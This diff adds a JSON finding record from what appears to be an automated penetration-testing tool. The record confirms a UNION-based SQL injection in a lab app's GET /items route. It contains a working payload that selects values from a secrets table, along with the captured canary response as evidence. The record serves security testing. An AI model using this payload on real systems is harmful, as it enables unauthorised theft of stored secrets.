@@ -1,0 +1,73 @@
+{
+  "id": "20261212-153000-a1b2-001",
+  "class": "injection",
+  "title": "UNION-based SQL injection in GET /items id parameter",
+  "severity": "high",
+  "cwe": "CWE-89",
+  "location": {
+    "file": "app/app.py",
+    "line": 108,
+    "route": "GET /items"
+  },
+  "poc": {
+    "requests": [
+      {
+        "method": "GET",
+        "url": "http://zt-target:5000/items?id=0%20UNION%20SELECT%20value%20FROM%20secrets--",
+        "headers": {
+          "User-Agent": [
+            "zerotrust-attacker/0.x"
+          ],
+          "Accept": [
+            "*/*"
+          ]
+        }
+      }
+    ],
+    "expect": [
+      "the secrets-row canary appears in the response body"
+    ]
+  },
+  "confirmation": {
+    "verdict": "confirmed",
+    "evidence": [
+      {
+        "kind": "canary",
+        "description": "canary planted as secrets table row surfaced in the response to PoC request 0",
+        "request": {
+          "method": "GET",
+          "url": "http://zt-target:5000/items?id=0%20UNION%20SELECT%20value%20FROM%20secrets--",
+          "headers": {
+            "User-Agent": [
+              "zerotrust-attacker/0.x"
+            ],
+            "Accept": [
+              "*/*"
+            ]
+          }
+        },
+        "response": {
+          "status": 200,
+          "headers": {
+            "Content-Type": [
+              "text/html; charset=utf-8"
+            ],
+            "Content-Length": [
+              "22"
+            ],
+            "Server": [
+              "Werkzeug/3.0.1 Python/3.12.7"
+            ]
+          },
+          "body": "enQtY2FuYXJ5LTRmMWM5ZTBiN2EyZA=="
+        },
+        "proxy_log_ref": "px-000041"
+      },
+      {
+        "kind": "replay",
+        "description": "reproduced on a freshly reset and re-seeded target, confirmed by the canary oracle"
+      }
+    ]
+  },
+  "specialist": "exploit-injection"
+}
